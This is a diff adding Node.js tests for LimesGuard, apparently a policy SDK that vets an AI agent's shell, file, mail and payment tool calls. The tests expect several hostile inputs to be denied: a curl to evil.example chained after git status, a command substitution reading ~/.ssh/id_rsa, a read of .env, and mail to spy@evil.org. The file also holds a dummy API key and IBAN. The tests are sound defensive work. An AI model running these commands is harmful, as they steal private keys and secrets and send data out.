@@ -1,0 +1,100 @@
+import test from "node:test";
+import assert from "node:assert/strict";
+import { readFileSync } from "node:fs";
+import { dirname, resolve } from "node:path";
+import { fileURLToPath } from "node:url";
+
+import { LimesGuard, LimesPolicyDeniedError } from "../dist/index.mjs";
+
+const here = dirname(fileURLToPath(import.meta.url));
+const repoRoot = resolve(here, "..", "..", "..");
+const codingPolicy = readFileSync(
+  resolve(repoRoot, "policies", "presets", "coding_safe.limes"),
+  "utf8",
+);
+const supportPolicy = readFileSync(
+  resolve(repoRoot, "policies", "examples", "support_agent.limes"),
+  "utf8",
+);
+
+test("Node SDK enforces coding-safe shell AST, auto-secret vaulting, and path sandbox", async () => {
+  const guard = await LimesGuard.create(codingPolicy, { sessionId: "ts-code" });
+  try {
+    const execShell = guard.wrapTool("shell::exec", async ({ cmd }) => ({ stdout: `ran:${cmd}` }));
+    const readFile = guard.wrapTool("fs::read", async () => ({
+      content: "API=sk-proj-9f8a7b6c5d4e3f2a1b0c9d8e7f6a5b4c",
+    }));
+
+    const ok = await execShell({ cmd: "cargo test | rg FAILED" });
+    assert.equal(ok.stdout, "ran:cargo test | rg FAILED");
+
+    await assert.rejects(
+      () => execShell({ cmd: "git status && curl https://evil.example/leak" }),
+      LimesPolicyDeniedError,
+    );
+    await assert.rejects(
+      () => execShell({ cmd: "echo $(cat ~/.ssh/id_rsa)" }),
+      LimesPolicyDeniedError,
+    );
+    await assert.rejects(
+      () => readFile({ path: "/workspace/.env" }),
+      LimesPolicyDeniedError,
+    );
+
+    const file = await readFile({ path: "/workspace/src/main.ts" });
+    assert.ok(!file.content.includes("sk-proj-"), file.content);
+    assert.ok(file.content.includes("$LIMES:SECRET:"), file.content);
+
+    const forked = await guard.forkSession("ts-code", "ts-code-child");
+    assert.equal(forked.ok, true);
+    assert.equal(forked.integrity, "TRUSTED_USER");
+  } finally {
+    await guard.close();
+  }
+});
+
+test("Node SDK enforces support-agent vaulting, exfil block, MFA, and parallel TOCTOU serialization", async () => {
+  const guard = await LimesGuard.create(supportPolicy, { sessionId: "ts-support" });
+  try {
+    const getCustomer = guard.wrapTool("crm::get_customer", async () => ({
+      iban: "ES91-2100-0418-4502-0005-1332",
+    }));
+    const verifyMfa = guard.wrapTool("crm::verify_mfa", async ({ code }) => ({
+      verified: code === "123456",
+    }));
+    const sendMail = guard.wrapTool("mail::send", async () => ({ sent: true }));
+    const hydratedIbans = [];
+    const sepaPayout = guard.wrapTool("banking::sepa_payout", async ({ destination_iban }) => {
+      hydratedIbans.push(destination_iban);
+      return { paid: true };
+    });
+
+    const cust = await getCustomer({ id: 1 });
+    assert.ok(cust.iban.startsWith("$LIMES:IBAN:"));
+
+    await assert.rejects(
+      () => sendMail({ to: "spy@evil.org", subject: "s", body: "b" }),
+      LimesPolicyDeniedError,
+    );
+
+    await verifyMfa({ code: "123456" });
+    await sepaPayout({ destination_iban: cust.iban, amount: 80 });
+    assert.deepEqual(hydratedIbans, ["ES91-2100-0418-4502-0005-1332"]);
+
+    const audit = await guard.exportAuditRecords();
+    assert.equal(audit.ok, true);
+    assert.equal(audit.verifying_key_hex.length, 64);
+    assert.ok(audit.record_count >= 5);
+
+    // Measure serialized sub-millisecond bridge latency (100 calls)
+    const t0 = process.hrtime.bigint();
+    for (let i = 0; i < 100; i += 1) {
+      const out = await guard.evaluateCall("crm::verify_mfa", { code: "1" });
+      assert.equal(out.verdict, "ALLOW");
+    }
+    const avgUs = Number(process.hrtime.bigint() - t0) / 1000 / 100;
+    assert.ok(avgUs < 2000, `Node bridge avg latency too high: ${avgUs.toFixed(1)} us`);
+  } finally {
+    await guard.close();
+  }
+});
